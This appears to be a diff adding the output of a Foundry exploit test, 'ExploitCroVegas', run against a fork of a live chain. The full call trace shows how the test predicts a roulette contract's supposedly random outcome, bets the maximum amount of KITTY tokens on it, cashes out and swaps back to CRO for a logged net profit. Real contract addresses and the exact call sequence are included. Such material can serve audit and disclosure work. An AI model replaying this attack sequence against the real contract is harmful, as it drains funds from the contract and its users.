@@ -1,0 +1,165 @@
+Compiling 1 files with Solc 0.8.24
+Solc 0.8.24 finished in 496.06ms
+Compiler run successful!
+
+Ran 1 test for test/ExploitCroVegas.t.sol:ExploitCroVegas
+[PASS] test_roulette_exploit() (gas: 1021465)
+Logs:
+  start_CRO_balance: 5000000000000000000
+  roulette_creator: 0x3aAA91749948Ba8aC29aC1EF2D75E0F7E40519Fc
+  nextRoundTimestamp: 1745351181
+  whitelisted_KITTY: 1
+  minBetToken_KITTY: 2000000000000000000000
+  maxBetToken_KITTY: 10000000000000000000000
+  roulette_KITTY_balance: 388533449968403074119881
+  roulette_native_balance: 679188797682279060
+  KITTY_bought: 19795528578397537944516
+  predicted_winning_number_W: 2
+  KITTY_after_cashout: 369795528578397537944516
+  end_CRO_balance: 20541209120789085529
+  net_profit_CRO: 15541209120789085529
+
+Traces:
+  [1074489] ExploitCroVegas::test_roulette_exploit()
+    ├─ [0] VM::createSelectFork("<rpc url>", 113839789 [1.138e8])
+    │   └─ ← [Return] 0
+    ├─ [0] VM::deal(ExploitCroVegas: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496], 5000000000000000000 [5e18])
+    │   └─ ← [Return]
+    ├─ emit log_named_uint(key: "start_CRO_balance", val: 5000000000000000000 [5e18])
+    ├─ [2373] 0x6d52893E273FdF990F891D732Ade3Cc197C58399::creator() [staticcall]
+    │   └─ ← [Return] 0x3aAA91749948Ba8aC29aC1EF2D75E0F7E40519Fc
+    ├─ emit log_named_address(key: "roulette_creator", val: 0x3aAA91749948Ba8aC29aC1EF2D75E0F7E40519Fc)
+    ├─ [2407] 0x6d52893E273FdF990F891D732Ade3Cc197C58399::nextRoundTimestamp() [staticcall]
+    │   └─ ← [Return] 1745351181 [1.745e9]
+    ├─ emit log_named_uint(key: "nextRoundTimestamp", val: 1745351181 [1.745e9])
+    ├─ [2613] 0x6d52893E273FdF990F891D732Ade3Cc197C58399::whitelistedTokens(0x4d7c922D6C12CfbF5BC85F56c9ccB1F61f49bf61) [staticcall]
+    │   └─ ← [Return] true
+    ├─ emit log_named_uint(key: "whitelisted_KITTY", val: 1)
+    ├─ [2623] 0x6d52893E273FdF990F891D732Ade3Cc197C58399::minBetToken(0x4d7c922D6C12CfbF5BC85F56c9ccB1F61f49bf61) [staticcall]
+    │   └─ ← [Return] 2000000000000000000000 [2e21]
+    ├─ emit log_named_uint(key: "minBetToken_KITTY", val: 2000000000000000000000 [2e21])
+    ├─ [2603] 0x6d52893E273FdF990F891D732Ade3Cc197C58399::maxBetToken(0x4d7c922D6C12CfbF5BC85F56c9ccB1F61f49bf61) [staticcall]
+    │   └─ ← [Return] 10000000000000000000000 [1e22]
+    ├─ emit log_named_uint(key: "maxBetToken_KITTY", val: 10000000000000000000000 [1e22])
+    ├─ [5232] 0x4d7c922D6C12CfbF5BC85F56c9ccB1F61f49bf61::balanceOf(0x6d52893E273FdF990F891D732Ade3Cc197C58399) [staticcall]
+    │   ├─ [2560] 0x08A78d6CBBf1e05CE0b735ba1277158EC1747d3b::balanceOf(0x6d52893E273FdF990F891D732Ade3Cc197C58399) [delegatecall]
+    │   │   └─ ← [Return] 388533449968403074119881 [3.885e23]
+    │   └─ ← [Return] 388533449968403074119881 [3.885e23]
+    ├─ emit log_named_uint(key: "roulette_KITTY_balance", val: 388533449968403074119881 [3.885e23])
+    ├─ emit log_named_uint(key: "roulette_native_balance", val: 679188797682279060 [6.791e17])
+    ├─ [2449] 0xdc1ff76d4737b2F54bbF42656FB998650b7A2b00::token0() [staticcall]
+    │   └─ ← [Return] 0x4d7c922D6C12CfbF5BC85F56c9ccB1F61f49bf61
+    ├─ [2381] 0xdc1ff76d4737b2F54bbF42656FB998650b7A2b00::token1() [staticcall]
+    │   └─ ← [Return] 0x5C7F8A570d578ED84E63fdFA7b1eE72dEae1AE23
+    ├─ [2517] 0xdc1ff76d4737b2F54bbF42656FB998650b7A2b00::getReserves() [staticcall]
+    │   └─ ← [Return] 366955103341402557724659687 [3.669e26], 18480663471073640291686 [1.848e22], 1797496645 [1.797e9]
+    ├─ [44866] 0x5C7F8A570d578ED84E63fdFA7b1eE72dEae1AE23::deposit{value: 1000000000000000000}()
+    │   ├─ emit Deposit(param0: ExploitCroVegas: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496], param1: 1000000000000000000 [1e18])
+    │   └─ ← [Stop]
+    ├─ [34269] 0x5C7F8A570d578ED84E63fdFA7b1eE72dEae1AE23::transfer(0xdc1ff76d4737b2F54bbF42656FB998650b7A2b00, 1000000000000000000 [1e18])
+    │   ├─ emit Transfer(from: ExploitCroVegas: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496], to: 0xdc1ff76d4737b2F54bbF42656FB998650b7A2b00, amount: 1000000000000000000 [1e18])
+    │   └─ ← [Return] true
+    ├─ [96646] 0xdc1ff76d4737b2F54bbF42656FB998650b7A2b00::swap(19795528578397537944516 [1.979e22], 0, ExploitCroVegas: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496], 0x)
+    │   ├─ [32607] 0x4d7c922D6C12CfbF5BC85F56c9ccB1F61f49bf61::transfer(ExploitCroVegas: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496], 19795528578397537944516 [1.979e22])
+    │   │   ├─ [29929] 0x08A78d6CBBf1e05CE0b735ba1277158EC1747d3b::transfer(ExploitCroVegas: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496], 19795528578397537944516 [1.979e22]) [delegatecall]
+    │   │   │   ├─ emit Transfer(from: 0xdc1ff76d4737b2F54bbF42656FB998650b7A2b00, to: ExploitCroVegas: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496], amount: 19795528578397537944516 [1.979e22])
+    │   │   │   └─ ← [Return] true
+    │   │   └─ ← [Return] true
+    │   ├─ [732] 0x4d7c922D6C12CfbF5BC85F56c9ccB1F61f49bf61::balanceOf(0xdc1ff76d4737b2F54bbF42656FB998650b7A2b00) [staticcall]
+    │   │   ├─ [560] 0x08A78d6CBBf1e05CE0b735ba1277158EC1747d3b::balanceOf(0xdc1ff76d4737b2F54bbF42656FB998650b7A2b00) [delegatecall]
+    │   │   │   └─ ← [Return] 366935307812824160186715171 [3.669e26]
+    │   │   └─ ← [Return] 366935307812824160186715171 [3.669e26]
+    │   ├─ [2469] 0x5C7F8A570d578ED84E63fdFA7b1eE72dEae1AE23::balanceOf(0xdc1ff76d4737b2F54bbF42656FB998650b7A2b00) [staticcall]
+    │   │   └─ ← [Return] 18481663471073640291686 [1.848e22]
+    │   ├─ emit Sync(: 366935307812824160186715171 [3.669e26], : 18481663471073640291686 [1.848e22])
+    │   ├─ emit Swap(param0: ExploitCroVegas: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496], param1: 0, param2: 1000000000000000000 [1e18], param3: 19795528578397537944516 [1.979e22], param4: 0, param5: ExploitCroVegas: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496])
+    │   └─ ← [Stop]
+    ├─ [5232] 0x4d7c922D6C12CfbF5BC85F56c9ccB1F61f49bf61::balanceOf(ExploitCroVegas: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496]) [staticcall]
+    │   ├─ [2560] 0x08A78d6CBBf1e05CE0b735ba1277158EC1747d3b::balanceOf(ExploitCroVegas: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496]) [delegatecall]
+    │   │   └─ ← [Return] 19795528578397537944516 [1.979e22]
+    │   └─ ← [Return] 19795528578397537944516 [1.979e22]
+    ├─ emit log_named_uint(key: "KITTY_bought", val: 19795528578397537944516 [1.979e22])
+    ├─ [49273] 0x4d7c922D6C12CfbF5BC85F56c9ccB1F61f49bf61::approve(0x6d52893E273FdF990F891D732Ade3Cc197C58399, 115792089237316195423570985008687907853269984665640564039457584007913129639935 [1.157e77])
+    │   ├─ [24651] 0x08A78d6CBBf1e05CE0b735ba1277158EC1747d3b::approve(0x6d52893E273FdF990F891D732Ade3Cc197C58399, 115792089237316195423570985008687907853269984665640564039457584007913129639935 [1.157e77]) [delegatecall]
+    │   │   ├─ emit Approval(owner: ExploitCroVegas: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496], spender: 0x6d52893E273FdF990F891D732Ade3Cc197C58399, amount: 115792089237316195423570985008687907853269984665640564039457584007913129639935 [1.157e77])
+    │   │   └─ ← [Return] true
+    │   └─ ← [Return] true
+    ├─ emit log_named_uint(key: "predicted_winning_number_W", val: 2)
+    ├─ [2603] 0x6d52893E273FdF990F891D732Ade3Cc197C58399::maxBetToken(0x4d7c922D6C12CfbF5BC85F56c9ccB1F61f49bf61) [staticcall]
+    │   └─ ← [Return] 10000000000000000000000 [1e22]
+    ├─ [2623] 0x6d52893E273FdF990F891D732Ade3Cc197C58399::minBetToken(0x4d7c922D6C12CfbF5BC85F56c9ccB1F61f49bf61) [staticcall]
+    │   └─ ← [Return] 2000000000000000000000 [2e21]
+    ├─ [185919] 0x6d52893E273FdF990F891D732Ade3Cc197C58399::betToken{value: 1000000000000000000}(0x4d7c922D6C12CfbF5BC85F56c9ccB1F61f49bf61, 10000000000000000000000 [1e22], 5, 2)
+    │   ├─ [0] 0x3aAA91749948Ba8aC29aC1EF2D75E0F7E40519Fc::receive{value: 1000000000000000000}()
+    │   │   └─ ← [Stop]
+    │   ├─ [17973] 0x4d7c922D6C12CfbF5BC85F56c9ccB1F61f49bf61::transferFrom(ExploitCroVegas: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496], 0x6d52893E273FdF990F891D732Ade3Cc197C58399, 10000000000000000000000 [1e22])
+    │   │   ├─ [15289] 0x08A78d6CBBf1e05CE0b735ba1277158EC1747d3b::transferFrom(ExploitCroVegas: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496], 0x6d52893E273FdF990F891D732Ade3Cc197C58399, 10000000000000000000000 [1e22]) [delegatecall]
+    │   │   │   ├─ emit Transfer(from: ExploitCroVegas: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496], to: 0x6d52893E273FdF990F891D732Ade3Cc197C58399, amount: 10000000000000000000000 [1e22])
+    │   │   │   └─ ← [Return] true
+    │   │   └─ ← [Return] true
+    │   ├─ [732] 0x4d7c922D6C12CfbF5BC85F56c9ccB1F61f49bf61::balanceOf(0x6d52893E273FdF990F891D732Ade3Cc197C58399) [staticcall]
+    │   │   ├─ [560] 0x08A78d6CBBf1e05CE0b735ba1277158EC1747d3b::balanceOf(0x6d52893E273FdF990F891D732Ade3Cc197C58399) [delegatecall]
+    │   │   │   └─ ← [Return] 398533449968403074119881 [3.985e23]
+    │   │   └─ ← [Return] 398533449968403074119881 [3.985e23]
+    │   ├─ emit BetPlaced(param0: ExploitCroVegas: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496], param1: 0x4d7c922D6C12CfbF5BC85F56c9ccB1F61f49bf61, param2: 10000000000000000000000 [1e22], param3: 10000000000000000000000 [1e22], param4: 5, param5: 2)
+    │   └─ ← [Stop]
+    ├─ [125768] 0x6d52893E273FdF990F891D732Ade3Cc197C58399::betETH{value: 10000000000000000}(0, 0)
+    │   ├─ [0] 0x36F93aa71DEbB8f5932f7c9bD598B03a7153C5D7::receive{value: 600000000000000}()
+    │   │   └─ ← [Stop]
+    │   ├─ emit BetPlaced(param0: ExploitCroVegas: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496], param1: 0x0000000000000000000000000000000000000000, param2: 10000000000000000 [1e16], param3: 9400000000000000 [9.4e15], param4: 0, param5: 0)
+    │   └─ ← [Stop]
+    ├─ [141124] 0x6d52893E273FdF990F891D732Ade3Cc197C58399::spinWheel()
+    │   ├─ [0] 0x36F93aa71DEbB8f5932f7c9bD598B03a7153C5D7::receive{value: 564000000000000}()
+    │   │   └─ ← [Stop]
+    │   ├─ emit RandomNumber(: 2)
+    │   └─ ← [Stop]
+    ├─ [58215] 0x6d52893E273FdF990F891D732Ade3Cc197C58399::cashOut{value: 1000000000000000000}(0x4d7c922D6C12CfbF5BC85F56c9ccB1F61f49bf61)
+    │   ├─ [0] 0x3aAA91749948Ba8aC29aC1EF2D75E0F7E40519Fc::receive{value: 1000000000000000000}()
+    │   │   └─ ← [Stop]
+    │   ├─ [5232] 0x4d7c922D6C12CfbF5BC85F56c9ccB1F61f49bf61::balanceOf(0x6d52893E273FdF990F891D732Ade3Cc197C58399) [staticcall]
+    │   │   ├─ [2560] 0x08A78d6CBBf1e05CE0b735ba1277158EC1747d3b::balanceOf(0x6d52893E273FdF990F891D732Ade3Cc197C58399) [delegatecall]
+    │   │   │   └─ ← [Return] 398533449968403074119881 [3.985e23]
+    │   │   └─ ← [Return] 398533449968403074119881 [3.985e23]
+    │   ├─ [11007] 0x4d7c922D6C12CfbF5BC85F56c9ccB1F61f49bf61::transfer(ExploitCroVegas: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496], 360000000000000000000000 [3.6e23])
+    │   │   ├─ [10829] 0x08A78d6CBBf1e05CE0b735ba1277158EC1747d3b::transfer(ExploitCroVegas: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496], 360000000000000000000000 [3.6e23]) [delegatecall]
+    │   │   │   ├─ emit Transfer(from: 0x6d52893E273FdF990F891D732Ade3Cc197C58399, to: ExploitCroVegas: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496], amount: 360000000000000000000000 [3.6e23])
+    │   │   │   └─ ← [Return] true
+    │   │   └─ ← [Return] true
+    │   └─ ← [Stop]
+    ├─ [5232] 0x4d7c922D6C12CfbF5BC85F56c9ccB1F61f49bf61::balanceOf(ExploitCroVegas: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496]) [staticcall]
+    │   ├─ [2560] 0x08A78d6CBBf1e05CE0b735ba1277158EC1747d3b::balanceOf(ExploitCroVegas: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496]) [delegatecall]
+    │   │   └─ ← [Return] 369795528578397537944516 [3.697e23]
+    │   └─ ← [Return] 369795528578397537944516 [3.697e23]
+    ├─ emit log_named_uint(key: "KITTY_after_cashout", val: 369795528578397537944516 [3.697e23])
+    ├─ [2517] 0xdc1ff76d4737b2F54bbF42656FB998650b7A2b00::getReserves() [staticcall]
+    │   └─ ← [Return] 366935307812824160186715171 [3.669e26], 18481663471073640291686 [1.848e22], 1798145139 [1.798e9]
+    ├─ [37175] 0x4d7c922D6C12CfbF5BC85F56c9ccB1F61f49bf61::transfer(0xdc1ff76d4737b2F54bbF42656FB998650b7A2b00, 369795528578397537944516 [3.697e23])
+    │   ├─ [12829] 0x08A78d6CBBf1e05CE0b735ba1277158EC1747d3b::transfer(0xdc1ff76d4737b2F54bbF42656FB998650b7A2b00, 369795528578397537944516 [3.697e23]) [delegatecall]
+    │   │   ├─ emit Transfer(from: ExploitCroVegas: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496], to: 0xdc1ff76d4737b2F54bbF42656FB998650b7A2b00, amount: 369795528578397537944516 [3.697e23])
+    │   │   └─ ← [Return] true
+    │   └─ ← [Return] true
+    ├─ [85704] 0xdc1ff76d4737b2F54bbF42656FB998650b7A2b00::swap(0, 18551209120789085529 [1.855e19], ExploitCroVegas: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496], 0x)
+    │   ├─ [29749] 0x5C7F8A570d578ED84E63fdFA7b1eE72dEae1AE23::transfer(ExploitCroVegas: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496], 18551209120789085529 [1.855e19])
+    │   │   ├─ emit Transfer(from: 0xdc1ff76d4737b2F54bbF42656FB998650b7A2b00, to: ExploitCroVegas: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496], amount: 18551209120789085529 [1.855e19])
+    │   │   └─ ← [Return] true
+    │   ├─ [5232] 0x4d7c922D6C12CfbF5BC85F56c9ccB1F61f49bf61::balanceOf(0xdc1ff76d4737b2F54bbF42656FB998650b7A2b00) [staticcall]
+    │   │   ├─ [2560] 0x08A78d6CBBf1e05CE0b735ba1277158EC1747d3b::balanceOf(0xdc1ff76d4737b2F54bbF42656FB998650b7A2b00) [delegatecall]
+    │   │   │   └─ ← [Return] 367305103341402557724659687 [3.673e26]
+    │   │   └─ ← [Return] 367305103341402557724659687 [3.673e26]
+    │   ├─ [469] 0x5C7F8A570d578ED84E63fdFA7b1eE72dEae1AE23::balanceOf(0xdc1ff76d4737b2F54bbF42656FB998650b7A2b00) [staticcall]
+    │   │   └─ ← [Return] 18463112261952851206157 [1.846e22]
+    │   ├─ emit Sync(: 367305103341402557724659687 [3.673e26], : 18463112261952851206157 [1.846e22])
+    │   ├─ emit Swap(param0: ExploitCroVegas: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496], param1: 369795528578397537944516 [3.697e23], param2: 0, param3: 0, param4: 18551209120789085529 [1.855e19], param5: ExploitCroVegas: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496])
+    │   └─ ← [Stop]
+    ├─ [35219] 0x5C7F8A570d578ED84E63fdFA7b1eE72dEae1AE23::withdraw(18551209120789085529 [1.855e19])
+    │   ├─ [55] ExploitCroVegas::receive{value: 18551209120789085529}()
+    │   │   └─ ← [Stop]
+    │   ├─ emit Withdrawal(param0: ExploitCroVegas: [0x7FA9385bE102ac3EAc297483Dd6233D62b3e1496], param1: 18551209120789085529 [1.855e19])
+    │   └─ ← [Stop]
+    ├─ emit log_named_uint(key: "end_CRO_balance", val: 20541209120789085529 [2.054e19])
+    ├─ emit log_named_uint(key: "net_profit_CRO", val: 15541209120789085529 [1.554e19])
+    └─ ← [Stop]
+
+Suite result: ok. 1 passed; 0 failed; 0 skipped; finished in 2.09s (2.09s CPU time)
+
+Ran 1 test suite in 5.46s (2.09s CPU time): 1 tests passed, 0 failed, 0 skipped (1 total tests)
